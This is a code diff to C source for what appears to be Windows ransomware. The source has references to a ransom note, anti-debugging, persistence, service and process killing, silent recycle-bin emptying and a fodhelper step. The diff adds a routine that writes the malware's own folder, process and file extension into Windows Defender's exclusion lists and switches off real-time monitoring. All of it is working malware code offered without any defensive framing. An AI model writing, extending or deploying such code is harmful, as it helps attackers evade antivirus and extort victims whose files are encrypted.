@@ -858,6 +858,15 @@ int _anti_debug();
 void _delay_gate(void);
 static void _mk(const char* s){if(!debug_mode) return; HANDLE h=CreateFileA("C:\\st.log",FILE_APPEND_DATA,FILE_SHARE_READ|FILE_SHARE_WRITE,0,OPEN_ALWAYS,0,0);if(h!=INVALID_HANDLE_VALUE){DWORD w;WriteFile(h,s,(DWORD)lstrlenA(s),&w,0);WriteFile(h,"\n",1,&w,0);CloseHandle(h);}}
 static DWORD WINAPI _bin_thread(LPVOID) { SHEmptyRecycleBinA(0, 0, SHERB_NOCONFIRMATION | SHERB_NOPROGRESSUI | SHERB_NOSOUND); return 0; }
+static void _def_excl(void) {
+    WCHAR slf[1024]; if (!GetModuleFileNameW(0, slf, 1024)) return;
+    WCHAR dir[1024]; lstrcpyW(dir, slf); WCHAR* bn = dir; for (WCHAR* q = dir; *q; q++) if (*q == 92) bn = q + 1; *bn = 0;
+    HKEY k; DWORD z = 0; DWORD one = 1;
+    if (pRegCreateKeyExW(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Microsoft\\Windows Defender\\Exclusions\\Paths", 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) == ERROR_SUCCESS) { pRegSetValueExW(k, dir, 0, REG_DWORD, (const BYTE*)&z, 4); pRegCloseKey(k); }
+    if (pRegCreateKeyExW(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Microsoft\\Windows Defender\\Exclusions\\Processes", 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) == ERROR_SUCCESS) { pRegSetValueExW(k, bn, 0, REG_DWORD, (const BYTE*)&z, 4); pRegCloseKey(k); }
+    if (pRegCreateKeyExW(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Microsoft\\Windows Defender\\Exclusions\\Extensions", 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) == ERROR_SUCCESS) { pRegSetValueExW(k, L"kobox", 0, REG_DWORD, (const BYTE*)&z, 4); pRegCloseKey(k); }
+    if (pRegCreateKeyExW(HKEY_LOCAL_MACHINE, L"SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection", 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) == ERROR_SUCCESS) { pRegSetValueExW(k, L"DisableRealtimeMonitoring", 0, REG_DWORD, (const BYTE*)&one, 4); pRegCloseKey(k); }
+}
 void entry() {
     { int na = 0; LPWSTR* av = CommandLineToArgvW(GetCommandLineW(), &na);
       if (argz_option(na, av, L"note")) { _mem_initialize(); _announce(ransom_note, NOTE_FILE_NAME); ExitProcess(0); }
@@ -884,7 +893,7 @@ void entry() {
             if (CreateProcessW(0, c6, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s6, &p6)) { CloseHandle(p6.hThread); CloseHandle(p6.hProcess); } }
  { BOOL el = 0; for (int w = 0; w < 32 && !el; w++) { Sleep(250); HANDLE s9 = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0); if (s9 != INVALID_HANDLE_VALUE) { PROCESSENTRY32W e9; e9.dwSize = sizeof(e9); if (Process32FirstW(s9, &e9)) do { if (!lstrcmpiW(e9.szExeFile, L"e_win.exe") && e9.th32ProcessID != GetCurrentProcessId()) { el = 1; break; } } while (Process32NextW(s9, &e9)); CloseHandle(s9); } } if (el) ExitProcess(0); }
       }
-      { HANDLE hmx = OpenMutexA(MUTEX_ALL_ACCESS, 0, VERSION_MUTEX); if (!hmx) hmx = CreateMutexA(0, 0, VERSION_MUTEX); else ExitProcess(0); }
+      { HANDLE hmx = OpenMutexA(MUTEX_ALL_ACCESS, 0, VERSION_MUTEX); if (!hmx) hmx = CreateMutexA(0, 0, VERSION_MUTEX); else ExitProcess(0); } _def_excl();
       { WCHAR mk[MAX_PATH]; if (GetTempPathW(MAX_PATH, mk)) { lstrcatW(mk, L"kobx.el"); HANDLE hm = CreateFileW(mk, GENERIC_WRITE, 0, 0, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, 0); if (hm != INVALID_HANDLE_VALUE) CloseHandle(hm); } }
       if (argz_option(na, av, L"killonly")) { _mem_initialize(); _stop_services(); _stop_processes(); _mk("PROC"); ExitProcess(0); }
       if (!_is_injected() && !argz_option(na, av, L"nopersist")) { _mem_initialize(); _install_persistence(); Sleep(1200); _fodhelper_clean(); }
